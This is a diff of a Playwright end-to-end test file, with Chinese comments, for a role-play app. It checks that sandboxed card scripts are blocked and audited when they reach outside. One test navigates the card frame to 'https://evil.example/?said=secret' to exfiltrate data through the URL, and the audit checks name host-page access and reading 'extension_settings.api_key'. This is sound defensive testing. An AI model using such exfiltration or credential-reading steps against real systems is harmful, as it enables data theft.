@@ -10,6 +10,7 @@ import {join} from "node:path";
 
 import {expect, test} from "@playwright/test";
 import type {Page} from "@playwright/test";
+import {FRONTEND_CARD, TAVERN_FRONTEND_CARD} from "@notnotype/nb-tavern-card/samples";
 import {buildCardPng, SAMPLE_CARD} from "@notnotype/nb-tavern-card/testing";
 import {createTestTmpRoot} from "@notnotype/neuro-book-test-support/tmp";
 
@@ -20,7 +21,8 @@ import type {ProcessHandle, ProductServer} from "./fixtures";
 
 // 后一条接着前一条演过的局。
 test.describe.configure({mode: "serial"});
-test.use({actionTimeout: 15_000});
+// 两层沙箱在 Chrome 里各占一个进程时，Playwright 1.61 看不到里面那一层。这里只关掉进程隔离，沙箱与内容安全策略的规矩不变。
+test.use({actionTimeout: 15_000, launchOptions: {args: ["--disable-features=IsolateSandboxedIframes"]}});
 
 let tmp = "";
 let projectDir = "";
@@ -349,4 +351,235 @@ test("390 宽：能发话，页面没有横向溢出", async ({page}) => {
     await composer(page).locator("[data-rp-send]").click();
     await expect(turns(page)).toHaveCount(count + 2);
     await expect(turns(page).last()).toContainText("雨停了。");
+});
+
+/** 从卡架选一张 JSON 卡，停在检查报告。 */
+async function begin(page: Page, name: string, card: object): Promise<void> {
+    const change = page.locator("[data-rp-change-card]");
+    const add = page.locator("[data-rp-shelf] [data-rp-import]");
+    // 前面的用例留下局时先停在那一局，单独跑这一条时直接是卡架。
+    await expect(change.or(add).first()).toBeVisible();
+    if (await change.isVisible()) await change.click();
+    await add.click();
+    await page.locator("[data-rp-file]").setInputFiles({name: `${name}.json`, mimeType: "application/json", buffer: Buffer.from(JSON.stringify(card))});
+    await expect(dialog(page).locator("[data-rp-frontend]")).toContainText("读取本局状态");
+}
+async function start(page: Page): Promise<void> {
+    await dialog(page).getByRole("button", {name: "导入", exact: true}).click();
+    await page.locator("[data-rp-player-name]").fill("林砚");
+    await dialog(page).getByRole("button", {name: "开始"}).click();
+    await expect(turns(page)).toHaveCount(1);
+}
+const cardFrame = (page: Page) => page.frameLocator("[data-rp-card-frame]").frameLocator("iframe");
+const onDesk = (page: Page, name: string) => cardFrame(page).locator(`[data-t="${name}"]`);
+/** 页面里任何网页发出的请求；被 CSP 挡下的不会走到这里。 */
+function watchOutside(page: Page): {readonly errors: string[]; readonly outside: string[]} {
+    const errors: string[] = [];
+    const outside: string[] = [];
+    page.on("console", (message) => {
+        if (message.type() === "error") errors.push(message.text());
+    });
+    page.on("pageerror", (error) => errors.push(String(error)));
+    page.on("request", (request) => {
+        const url = new URL(request.url());
+        if (url.protocol.startsWith("http") && url.hostname !== "127.0.0.1" && url.hostname !== "localhost") outside.push(request.url());
+    });
+    return {errors, outside};
+}
+const showIsland = async (page: Page, tab: string): Promise<void> => {
+    if (!await page.locator("[data-rp-island]").isVisible()) await page.locator('[data-titlebar-scene-action="radar"]').click();
+    await page.locator("[data-rp-island-tabs]").getByRole("tab", {name: tab}).click();
+};
+
+test("重前端卡：允许了才能做，改的变量跟着版本走；连外网、碰宿主、没允许的与超额的全被挡下并记下", async ({page}) => {
+    test.setTimeout(120_000);
+    await control("/reset", {});
+    const {errors, outside} = watchOutside(page);
+    await page.setViewportSize({width: 1440, height: 1000});
+    await openScene(page);
+    await begin(page, "守灯人手札", FRONTEND_CARD);
+    await expect(dialog(page).locator("[data-rp-stripped]")).toContainText("剥离了 4 处外部链接");
+    await expect(dialog(page).locator("[data-rp-stripped]")).toContainText("剥离了 1 段外部脚本");
+    await expect(dialog(page).locator("[data-rp-want-level='2']")).toContainText("请模型额外写一段");
+    await start(page);
+    await books(...Array.from({length: 12}, () => ({})));
+
+    // 缺省不运行；打开先问，决定以前没有卡片的代码在跑。
+    const panel = page.locator("[data-rp-card-panel]");
+    await expect(page.locator("[data-rp-card-frame]")).toHaveCount(0);
+    await page.locator("[data-rp-card-open]").click();
+    const permit = panel.locator("[data-rp-card-permissions]");
+    await expect(permit).toBeVisible();
+    await expect(page.locator("[data-rp-card-frame]")).toHaveCount(0);
+    await expect(permit.getByRole("switch", {name: "修改规则变量"})).toBeChecked();
+    await expect(permit.getByRole("switch", {name: "请模型额外写一段"})).not.toBeChecked();
+    await permit.locator("[data-rp-permit]").click();
+    await expect(onDesk(page, "title")).toHaveText("守灯人的案头");
+    await expect(onDesk(page, "oil")).toHaveText("7 / 10");
+    await expect(panel.locator("[data-rp-card-status]")).toContainText("零外网");
+
+    // 来源是不透明的，两层都只给执行脚本。
+    expect(await page.locator("[data-rp-card-frame]").getAttribute("sandbox")).toBe("allow-scripts");
+    expect(await page.frameLocator("[data-rp-card-frame]").locator("iframe").getAttribute("sandbox")).toBe("allow-scripts");
+    expect(await onDesk(page, "title").evaluate(() => [self.origin, typeof (self as {RTCPeerConnection?: unknown}).RTCPeerConnection])).toEqual(["null", "undefined"]);
+
+    // 填输入框：只填不发。
+    await cardFrame(page).locator("[data-draft]").first().click();
+    await expect(input(page)).toHaveValue(/我提着灯，沿石阶/u);
+    await expect(turns(page)).toHaveCount(1);
+
+    // 改变量：右侧“此刻”跟着变。
+    await showIsland(page, "此刻");
+    const oil = page.locator("[data-rp-island] [data-rp-var='灯油']");
+    await expect(oil).toContainText("7/10");
+    await onDesk(page, "less").click();
+    await expect(onDesk(page, "oil")).toHaveText("6 / 10");
+    await expect(oil).toContainText("6/10");
+    await onDesk(page, "roll").click();
+    await expect(onDesk(page, "said")).toHaveText(/^掷出 \d+，/u);
+
+    // 演一回合，在这一版上减一；重来的那一版不带它，翻回来还在。
+    await script("沈栖把灯芯拨高了一点。");
+    await input(page).press("Enter");
+    await expect(turns(page)).toHaveCount(3);
+    await expect(composer(page).locator("[data-rp-send]")).toBeVisible();
+    await expect(onDesk(page, "oil")).toHaveText("6 / 10");
+    await onDesk(page, "less").click();
+    await expect(oil).toContainText("5/10");
+    await script("钟声停了。");
+    await turns(page).last().hover();
+    await turns(page).last().getByRole("button", {name: "重来", exact: true}).click();
+    await expect(turns(page).last()).toContainText("钟声停了");
+    await expect(oil).toContainText("6/10");
+    await expect(onDesk(page, "oil")).toHaveText("6 / 10");
+    await turns(page).last().getByRole("button", {name: "前一种"}).click();
+    await expect(oil).toContainText("5/10");
+    await expect(onDesk(page, "oil")).toHaveText("5 / 10");
+    // 到这里为止没有一处报错：前面的都是正常使用。
+    expect(errors).toEqual([]);
+
+    // 没允许的生成被拒，因为是刚点的，再问一次；允许以后写得出来，请求没有工具。
+    await onDesk(page, "omen").click();
+    await expect(permit).toContainText("请模型额外写一段");
+    await expect(panel.locator("[data-rp-card-status]")).toContainText("已阻断 1 次越权");
+    await permit.locator("[data-rp-permit]").click();
+    await expect(permit).toHaveCount(0);
+    await script("东南有雾，宜迟不宜早。", "灯花爆了一下。");
+    await onDesk(page, "omen").click();
+    await expect(onDesk(page, "said")).toHaveText("东南有雾，宜迟不宜早。");
+    const asked = (await requests()).at(-1)!;
+    expect(asked.tools).toEqual([]);
+    expect(JSON.stringify(asked.messages)).toContain("关于第七声钟");
+
+    // 三个探针：外网、宿主页面、连着要十次。
+    await cardFrame(page).locator("summary").click();
+    await onDesk(page, "probe-fetch").click();
+    await expect(onDesk(page, "said")).toHaveText("外网：TypeError");
+    await onDesk(page, "probe-parent").click();
+    await expect(onDesk(page, "said")).toHaveText("宿主：SecurityError");
+    const before = (await requests()).length;
+    await onDesk(page, "probe-generate").click();
+    await expect(onDesk(page, "said")).toHaveText("要了十次：9 次被拒，QuotaExceeded");
+    expect((await requests()).length).toBe(before + 1);
+    expect(outside).toEqual([]);
+    await panel.locator("[data-rp-card-status]").click();
+    const audit = page.locator(".rp-audit-pop [data-rp-card-audit]");
+    await expect(audit.locator("[data-rp-block='network']")).toContainText("evil.example");
+    await expect(audit.locator("[data-rp-block='host']")).toContainText("window.parent.document");
+    await expect(audit.locator("[data-rp-block='quota']")).toContainText("9 次");
+    await expect(audit.locator("[data-rp-block='denied']")).toContainText("generateScoped");
+    await expect(audit.locator("[data-rp-card-usage]")).toContainText("2 次");
+    await page.keyboard.press("Escape");
+
+    // 探针以后画面照常，只有被挡下的那次外联报过错。
+    expect(errors.filter((text) => !text.includes("evil.example"))).toEqual([]);
+    errors.length = 0;
+
+    // 替玩家说话：允许了、又是刚点的，立刻发出。
+    await showIsland(page, "设定与缓存");
+    const settings = page.locator("[data-rp-card-settings]");
+    await settings.getByRole("switch", {name: "替你说一句话"}).click();
+    await expect(settings.getByRole("switch", {name: "替你说一句话"})).toBeChecked();
+    await input(page).fill("");
+    await script("门外的雾涌了进来。");
+    await onDesk(page, "go").click();
+    await expect(turns(page)).toHaveCount(5);
+    await expect(turns(page).nth(3)).toContainText("我把灯芯拨亮，推开了门。");
+    await expect(turns(page).last()).toContainText("雾涌了进来");
+
+    // 收回当场算数；刷新以后开关与允许都在；关掉就回到纯文字。
+    await settings.getByRole("switch", {name: "调用宿主掷骰"}).click();
+    await expect(settings.getByRole("switch", {name: "调用宿主掷骰"})).not.toBeChecked();
+    await onDesk(page, "roll").click();
+    await expect(onDesk(page, "said")).toContainText("PermissionDenied");
+    await page.reload();
+    await expect(onDesk(page, "oil")).toHaveText("5 / 10");
+    await expect(permit).toHaveCount(0);
+    await panel.locator("[data-rp-card-close]").click();
+    await expect(page.locator("[data-rp-card-frame]")).toHaveCount(0);
+    await expect(page.locator("[data-rp-card-open]")).toBeVisible();
+    await expect(turns(page)).toHaveCount(5);
+    expect(errors).toEqual([]);
+    expect(outside).toEqual([]);
+});
+
+test("为酒馆写的卡：兼容缺省关着，打开后变量、楼层与掷骰都接得上，酒馆的设置与直接生成仍被挡下", async ({page}) => {
+    await control("/reset", {});
+    const {errors, outside} = watchOutside(page);
+    await page.setViewportSize({width: 1440, height: 1000});
+    await openScene(page);
+    await begin(page, "雾港状态栏", TAVERN_FRONTEND_CARD);
+    await start(page);
+    await page.locator("[data-rp-card-open]").click();
+    const permit = page.locator("[data-rp-card-permissions]");
+    const compat = permit.getByRole("switch", {name: "兼容酒馆卡片接口"});
+    await expect(compat).not.toBeChecked();
+    await compat.click();
+    await permit.locator("[data-rp-permit]").click();
+    await expect(onDesk(page, "oil")).toHaveText("7 / 10");
+    await expect(onDesk(page, "where")).toContainText("第 0 楼");
+
+    await showIsland(page, "此刻");
+    await onDesk(page, "less").click();
+    await expect(onDesk(page, "oil")).toHaveText("6 / 10");
+    await expect(page.locator("[data-rp-island] [data-rp-var='灯油']")).toContainText("6/10");
+    await onDesk(page, "roll").click();
+    await expect(onDesk(page, "said")).toHaveText(/^掷出 [1-6]$/u);
+
+    const before = (await requests()).length;
+    await onDesk(page, "settings").click();
+    await expect(onDesk(page, "said")).toHaveText("设置：PermissionDenied");
+    await onDesk(page, "raw").click();
+    await expect(onDesk(page, "said")).toHaveText("生成：PermissionDenied");
+    expect((await requests()).length).toBe(before);
+    await permit.locator("[data-rp-permit-none]").click();
+    await showIsland(page, "设定与缓存");
+    const audit = page.locator("[data-rp-card-settings] [data-rp-card-audit]");
+    await expect(audit.locator("[data-rp-block='forbidden']")).toContainText("extension_settings.api_key");
+    await expect(audit.locator("[data-rp-block='denied']")).toContainText("generateScoped");
+    expect(errors).toEqual([]);
+
+    // 想把自己换成别的地址、把数据写在网址里带走：去不了，界面停用，能重新运行。
+    await onDesk(page, "oil").evaluate(() => {
+        location.href = "https://evil.example/?said=secret";
+    });
+    const stopped = page.locator("[data-rp-card-stopped]");
+    await expect(stopped).toBeVisible();
+    await expect(page.locator("[data-rp-card-frame]")).toHaveCount(0);
+    await expect(audit.locator("[data-rp-block='navigation']")).toBeVisible();
+    await stopped.locator("[data-rp-card-restart]").click();
+    await expect(onDesk(page, "oil")).toHaveText("6 / 10");
+    expect(outside).toEqual([]);
+});
+
+test("390 宽：卡片面板开着也没有横向溢出，仍看得到正文与输入框", async ({page}) => {
+    await page.setViewportSize({width: 390, height: 844});
+    await openScene(page);
+    await expect(onDesk(page, "oil")).toHaveText("6 / 10");
+    expect(await page.evaluate(() => document.documentElement.scrollWidth)).toBeLessThanOrEqual(390);
+    await expect(input(page)).toBeInViewport();
+    const panel = (await page.locator("[data-rp-card-panel]").boundingBox())!;
+    const stage = (await page.locator("[data-rp-stage]").boundingBox())!;
+    expect(panel.y - stage.y).toBeGreaterThan(180);
+    expect(panel.x + panel.width).toBeLessThanOrEqual(390);
 });
